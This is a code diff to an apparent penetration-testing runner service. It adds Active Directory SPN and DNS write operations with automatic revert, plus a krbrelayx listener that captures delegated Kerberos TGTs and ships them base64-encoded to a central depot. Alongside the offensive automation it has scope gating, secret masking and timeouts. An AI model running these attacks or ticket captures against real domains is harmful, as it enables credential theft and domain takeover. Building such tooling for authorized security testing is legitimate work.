@@ -1738,6 +1738,26 @@ def create_runner_app(settings: Settings | None = None, gate=None, routes=None) 
                     rbcd_wrote = False
                     result["change"] = delegation.rbcd_change_record(req)
                     result["change"]["reverted"] = bool(result.get("reverted"))
+            elif op in (delegation.Operation.addspn, delegation.Operation.dnstool):
+                out = await _exec(job, [script, *delegation.build_argv(req)], workdir=workdir)
+                if out is None:
+                    return
+                w = delegation.parse_write(out)
+                applied = job.get("returncode") == 0 and not w["error"]
+                result.update(applied=applied, error=w["error"])
+                if not applied:
+                    if job["status"] != "cancelled":
+                        job.update(status="failed", stderr=job.get("stderr") or (w.get("error") or "the write did not apply"))
+                    return
+                result["change"] = delegation.write_change_record(req)
+                if req.keep:
+                    result["change"]["reverted"] = False
+                    result["left_open"] = True
+                else:
+                    rbcd_wrote = True
+                    await _delegation_rbcd_revert(job, req, result, workdir)
+                    rbcd_wrote = False
+                    result["change"]["reverted"] = bool(result.get("reverted"))
             elif op == delegation.Operation.rbcd_remove:
                 out = await _exec(job, [script, *delegation.build_argv(req)], workdir=workdir)
                 if out is None:
@@ -1780,7 +1800,7 @@ def create_runner_app(settings: Settings | None = None, gate=None, routes=None) 
                     result["revert_failed"] = True
                 if result.get("revert_failed"):
                     result.setdefault("manual_revert",
-                                      " ".join([script, *delegation.build_rbcd_revert_argv(req, mask=True)]))
+                                      " ".join([script, *delegation.build_write_revert_argv(req, mask=True)]))
                     job["delegation"] = result
             procs.pop(job["id"], None)
             _shred(workdir)  # the getST ccache is clear on disk
@@ -1788,21 +1808,25 @@ def create_runner_app(settings: Settings | None = None, gate=None, routes=None) 
 
     async def _delegation_rbcd_revert(job: dict, req: delegation.DelegationRequest, result: dict,
                                       workdir: Path) -> None:
-        """Remove exactly our delegate_from SID from the victim's RBCD attribute. A failed revert is
-        LOUD: revert_failed + the exact masked manual command, reverted left False."""
-        out = await _exec(job, [delegation.BINARY[req.operation], *delegation.build_rbcd_revert_argv(req)],
-                          workdir=workdir)
+        """Take back exactly what one writing operation added (rbcd's remove, addspn -r, dnstool
+        ldapdelete). A failed revert is LOUD: revert_failed + the exact masked manual command."""
+        argv = delegation.build_write_revert_argv(req)
+        out = await _exec(job, [delegation.BINARY[req.operation], *argv], workdir=workdir)
         if out is None:
             result["revert_failed"] = True
             result["manual_revert"] = " ".join([delegation.BINARY[req.operation],
-                                                 *delegation.build_rbcd_revert_argv(req, mask=True)])
+                                                 *delegation.build_write_revert_argv(req, mask=True)])
             return
-        r = delegation.parse_rbcd_revert(out)
+        if req.operation is delegation.Operation.rbcd:
+            r = delegation.parse_rbcd_revert(out)
+        else:
+            w = delegation.parse_write(out)
+            r = {"reverted": job.get("returncode") == 0 and not w["error"], "error": w["error"]}
         result["reverted"] = r["reverted"]
         if not r["reverted"]:
             result["revert_failed"] = True
             result["manual_revert"] = " ".join([delegation.BINARY[req.operation],
-                                                 *delegation.build_rbcd_revert_argv(req, mask=True)])
+                                                 *delegation.build_write_revert_argv(req, mask=True)])
 
     async def run_shadowcred(job: dict, workdir: Path, req: shadowcred.ShadowCredRequest, lock: dict) -> None:
         """Standalone Shadow Credentials: nxc adds a KeyCredentialLink on the target, certipy auth turns
@@ -2475,6 +2499,36 @@ def create_runner_app(settings: Settings | None = None, gate=None, routes=None) 
                 "query_output": relay.parse_query_output(rec["stdout"]),
                 "files": files, "files_skipped": files_skipped}
 
+    def _relay_krb_collect(rec: dict) -> dict:
+        """Everything a krbrelayx export-mode listener captured: every .ccache under its loot
+        directory, base64'd, plus krbrelayx's own metadata lines. The bytes are KEY MATERIAL and go
+        straight back to the core's depot; the runner keeps none and shreds the workspace after."""
+        parsed = relay.parse_krbrelayx(rec["stdout"])
+        loot = Path(rec["workdir"]) / "loot"
+        tickets: list[dict] = []
+        found: set[str] = set()
+        for ccache in sorted(loot.rglob("*.ccache")) if loot.exists() else []:
+            try:
+                data = ccache.read_bytes()
+            except OSError:
+                continue
+            found.add(ccache.name)
+            account, realm = relay.ticket_name_parts(ccache.name)
+            pair = next((row for row in parsed["tickets"]
+                         if account and row.get("account", "").lower() == account.lower()),
+                        parsed["tickets"][len(tickets)] if len(tickets) < len(parsed["tickets"]) else {})
+            tickets.append({"name": ccache.name, "b64": base64.b64encode(data).decode("ascii"),
+                            "account": account or pair.get("account", ""),
+                            "realm": realm or pair.get("realm", ""),
+                            "service": pair.get("service", "")})
+        # A ticket krbrelayx says it saved but whose file cannot be read is still reported, without
+        # bytes: the core warns instead of reading a clean stop as "nothing came in".
+        for row in parsed["tickets"]:
+            prefix = f"{row.get('account', '')}@{row.get('realm', '')}".lower()
+            if prefix.strip("@") and not any(name.lower().startswith(prefix) for name in found):
+                tickets.append({"name": "", "b64": None, **row})
+        return {"tickets": tickets, "outcome": {"tickets": parsed["tickets"], "error": parsed["error"]}}
+
     def _relay_safe_status(rec: dict) -> dict:
         """The status a poll may see: liveness + the AD-write METADATA, never a secret. Parses the
         buffer but drops the secret-bearing fields (passwords, PFX paths, cert ids)."""
@@ -2496,6 +2550,11 @@ def create_runner_app(settings: Settings | None = None, gate=None, routes=None) 
                            "LAPS passwords" in rec["stdout"], "gMSA passwords" in rec["stdout"],
                            "Executing SQL:" in rec["stdout"], "DONE - attack finished" in rec["stdout"]]),
         }
+        if rec.get("scenario") == "krbrelayx":
+            # principals and services only: the ticket bytes are never read for a status poll
+            caught = relay.parse_krbrelayx(rec["stdout"])
+            status["tickets"] = caught["tickets"]
+            status["landed"] = status["landed"] or bool(caught["tickets"])
         if responder.is_responder(str(rec["scenario"])):
             # counts and the names asked for: a poll never sees a capture. The database is read
             # while the process writes to it; a moment it cannot be read is said, not hidden.
@@ -3156,6 +3215,54 @@ def create_runner_app(settings: Settings | None = None, gate=None, routes=None) 
         return {"id": sid, "status": "listening", "scenario": request.scenario.value,
                 "listener_ip": request.listener_ip, "argv": argv}
 
+    @app.post("/relay/krbrelayx")
+    async def relay_start_krbrelayx(request: relay.KrbRelayStartRequest) -> dict:
+        """Bring up krbrelayx in unconstrained-delegation export mode. It holds the delegating
+        account's Kerberos key (SECRET): that key is in the argv only, the record keeps the masked
+        command, and no key is returned. The DC and the listener address are gated; the listener's
+        life is bounded by timeout_s (a GNU timeout), and relay_stop/kill-switch tears it down and
+        reads the captured .ccache TGTs back."""
+        spec = request.spec
+        if spec.scenario is not relay.Scenario.krbrelayx:
+            raise HTTPException(409, "this endpoint starts scenario krbrelayx only")
+        egress = await _gate([_address(spec.relay_target, "krbrelayx needs the domain controller's address"),
+                              _address(spec.listener_ip, "krbrelayx needs the listener's address")],
+                             spec.action_class(), read=False, cap=False)
+        if len([r for r in relays.values() if r["status"] == "listening"]) >= settings.max_parallel_jobs:
+            raise HTTPException(429, "too many listeners running")
+        taken = _responder_ports_taken("")
+        if taken:
+            raise HTTPException(409, taken + ". Nothing was started.")
+        sid = f"relay-{uuid.uuid4().hex[:8]}"
+        try:
+            workdir = _workspace(sid, memory=True)
+            loot = workdir / "loot"
+            loot.mkdir(parents=True, exist_ok=True)
+        except OSError as exc:
+            raise HTTPException(507, f"could not create the listener's workspace: {exc}")
+        argv = relay.build_krbrelayx_argv(request, output_base=str(loot))
+        masked = relay.build_krbrelayx_argv(request, output_base=str(loot), mask=True)
+        try:
+            proc = await asyncio.create_subprocess_exec(
+                *argv, cwd=str(workdir), env=tool_env(workdir), start_new_session=True,
+                stdin=asyncio.subprocess.DEVNULL, stdout=asyncio.subprocess.PIPE,
+                stderr=asyncio.subprocess.STDOUT, limit=1024 * 1024,
+            )
+        except OSError as exc:
+            _shred(workdir)
+            raise HTTPException(502, f"could not start listener: {exc}")
+        rec = {
+            "id": sid, "status": "listening", "scenario": spec.scenario.value, "argv": masked,
+            "workdir": str(workdir), "stdout": "", "note": "", "proc": proc,
+            "started": datetime.now(timezone.utc).isoformat(timespec="seconds"),
+        }
+        relays[sid] = rec
+        task = asyncio.get_running_loop().create_task(_drain_relay(sid, proc))
+        tasks.add(task)
+        task.add_done_callback(tasks.discard)
+        return {"id": sid, "status": "listening", "scenario": spec.scenario.value,
+                "listener_ip": spec.listener_ip, "timeout_s": spec.timeout_s}
+
     @app.get("/relay/{sid}")
     async def relay_get(sid: str) -> dict:
         rec = relays.get(sid)
@@ -3211,6 +3318,8 @@ def create_runner_app(settings: Settings | None = None, gate=None, routes=None) 
                 # what Responder heard and captured is in the copy's database: read it whole and
                 # hand it to the core; the copy itself goes with the workspace, below
                 payload = {"responder": responder.read_session(workdir / "responder")}
+            elif rec.get("scenario") == "krbrelayx" and workdir.exists():
+                payload = _relay_krb_collect(rec)
             else:
                 payload = _relay_collect(rec) if workdir.exists() else {
                     "hashes": [], "pfx": {}, "outcome": relay.parse_relay_outcome(rec["stdout"])}
